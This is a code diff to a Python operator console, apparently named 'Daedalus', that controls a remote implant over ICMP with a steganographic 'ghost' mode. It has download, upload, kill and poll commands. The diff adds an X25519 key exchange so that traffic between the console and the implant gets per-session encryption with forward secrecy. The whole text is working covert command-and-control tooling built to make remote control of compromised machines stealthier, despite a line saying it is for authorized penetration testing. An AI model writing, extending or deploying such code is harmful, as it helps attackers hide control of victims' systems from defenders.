@@ -13,6 +13,7 @@ For authorized penetration testing only.
 """
 
 import argparse
+import hashlib
 import os
 import random
 import secrets
@@ -26,6 +27,7 @@ import zlib
 from cryptography.hazmat.primitives import hashes
 from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
 from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
+from cryptography.hazmat.primitives.asymmetric.x25519 import X25519PrivateKey, X25519PublicKey
 from cryptography.hazmat.backends import default_backend
 
 # ── ANSI ─────────────────────────────────────────────────────────
@@ -61,6 +63,8 @@ VERB_CMD_DOWNLOAD = ord('D')
 VERB_CMD_UPLOAD   = ord('U')
 VERB_CMD_UPLOAD_END = ord('X')
 VERB_CMD_KILL     = ord('K')
+VERB_CMD_HELLO    = ord('H')
+VERB_CMD_ACTIVATE = ord('A')
 
 VERB_RPL_ACK  = 0x80
 VERB_RPL_DATA = 0x81
@@ -90,21 +94,21 @@ def derive_key(password: str, salt: bytes) -> bytes:
     return kdf.derive(password.encode())
 
 
-def aes_gcm_encrypt(plaintext: bytes, password: str) -> bytes:
+def aes_gcm_encrypt(plaintext: bytes, password: str, session_key: bytes = None) -> bytes:
     salt = secrets.token_bytes(16)
-    key = derive_key(password, salt)
+    key = session_key if session_key else derive_key(password, salt)
     iv = secrets.token_bytes(12)
     enc = Cipher(algorithms.AES(key), modes.GCM(iv), backend=default_backend()).encryptor()
     ct = enc.update(plaintext) + enc.finalize()
     return salt + iv + ct + enc.tag
 
 
-def aes_gcm_decrypt(data: bytes, password: str) -> bytes | None:
+def aes_gcm_decrypt(data: bytes, password: str, session_key: bytes = None) -> bytes | None:
     if len(data) < CRYPTO_OVERHEAD + 1:
         return None
     salt, iv, tag = data[:16], data[16:28], data[-16:]
     ct = data[28:-16]
-    key = derive_key(password, salt)
+    key = session_key if session_key else derive_key(password, salt)
     try:
         dec = Cipher(algorithms.AES(key), modes.GCM(iv, tag), backend=default_backend()).decryptor()
         return dec.update(ct) + dec.finalize()
@@ -246,6 +250,15 @@ class Console:
         self.icmp_id = os.getpid() & 0xFFFF
         self.stego_id = stego_id_from_key(key)
         self._dormant = False
+        self._session_key = None
+
+    # ── Crypto dispatch ──
+
+    def _encrypt(self, plaintext: bytes) -> bytes:
+        return aes_gcm_encrypt(plaintext, self.key, self._session_key)
+
+    def _decrypt(self, data: bytes) -> bytes | None:
+        return aes_gcm_decrypt(data, self.key, self._session_key)
 
     # ── Low-level transport ──
 
@@ -364,11 +377,11 @@ class Console:
         else:
             for i in range(0, total, FRAME_DATA_MAX):
                 chunk = data[i:i + FRAME_DATA_MAX]
-                payload = aes_gcm_encrypt(build_frame(VERB_CMD_CHUNK, chunk), self.key)
+                payload = self._encrypt(build_frame(VERB_CMD_CHUNK, chunk))
                 reply = self._fast_send_recv(payload)
                 if reply is None:
                     return False
-                pt = aes_gcm_decrypt(reply, self.key)
+                pt = self._decrypt(reply)
                 if pt is None or pt[0] != VERB_RPL_ACK:
                     return False
                 sent = min(i + FRAME_DATA_MAX, total)
@@ -387,12 +400,12 @@ class Console:
             self.seq += 1
             return ok
         else:
-            payload = aes_gcm_encrypt(build_frame(cmd_byte, data), self.key)
+            payload = self._encrypt(build_frame(cmd_byte, data))
             reply = self._fast_send_recv(payload)
             self.seq += 1
             if reply is None:
                 return False
-            pt = aes_gcm_decrypt(reply, self.key)
+            pt = self._decrypt(reply)
             return pt is not None and pt[0] == VERB_RPL_ACK
 
     def recv_output(self) -> bytes:
@@ -401,11 +414,11 @@ class Console:
         output = bytearray()
         idle_count = 0
         while True:
-            payload = aes_gcm_encrypt(build_frame(VERB_CMD_POLL), self.key)
+            payload = self._encrypt(build_frame(VERB_CMD_POLL))
             reply = self._fast_send_recv(payload)
             if reply is None:
                 break
-            pt = aes_gcm_decrypt(reply, self.key)
+            pt = self._decrypt(reply)
             if pt is None or len(pt) < 2:
                 break
             verb, dlen = pt[0], pt[1]
@@ -429,6 +442,37 @@ class Console:
             self.seq += 1
             time.sleep(1)
         return bytes(output)
+
+    # ── ECDH handshake ──
+
+    def handshake(self) -> bool:
+        if self.mode != "fast":
+            return True
+        privkey = X25519PrivateKey.generate()
+        pubkey = privkey.public_key().public_bytes_raw()
+        if not self.send_chunks(pubkey):
+            _err("Handshake: send pubkey failed"); return False
+        if not self.send_cmd(VERB_CMD_HELLO):
+            _err("Handshake: HELLO failed"); return False
+        time.sleep(1)
+        peer_pub = self.recv_output()
+        if len(peer_pub) != 32:
+            _err(f"Handshake: bad pubkey ({len(peer_pub)}B)"); return False
+        shared = privkey.exchange(X25519PublicKey.from_public_bytes(peer_pub))
+        session_key = hashlib.sha256(shared + b"icarus-session").digest()
+        payload = aes_gcm_encrypt(build_frame(VERB_CMD_ACTIVATE), self.key)
+        reply = self._fast_send_recv(payload)
+        self.seq += 1
+        if reply is None:
+            _err("Handshake: activate no reply"); return False
+        pt = aes_gcm_decrypt(reply, self.key, session_key=session_key)
+        if pt is None:
+            pt = aes_gcm_decrypt(reply, self.key)
+        if pt is None or pt[0] != VERB_RPL_ACK:
+            _err("Handshake: activate failed"); return False
+        self._session_key = session_key
+        _ok("ECDH session established (forward secrecy)")
+        return True
 
     # ── High-level commands ──
 
@@ -528,6 +572,8 @@ class Console:
 
     def _status(self) -> str:
         mode_tag = f"ghost:0x{self.stego_id:04x}" if self.mode == "ghost" else "fast"
+        if self._session_key:
+            mode_tag += "+ecdh"
         state = f"{C.RED}dormant{C.R}" if self._dormant else f"{C.GRN}active{C.R}"
         return f"{C.DIM}[{C.R}{self.target} {C.DIM}|{C.R} {mode_tag} {C.DIM}|{C.R} {state} {C.DIM}| seq:{self.seq}]{C.R}"
 
@@ -537,6 +583,8 @@ class Console:
         mode_tag = f"ghost:0x{self.stego_id:04x}" if self.mode == "ghost" else "fast"
         print(f"\n  {C.B}Daedalus{C.R} — {self.target} [{C.CYN}{mode_tag}{C.R}]")
         print(f"  Type {C.DIM}help{C.R} for commands\n")
+
+        self.handshake()
 
         try:
             import readline
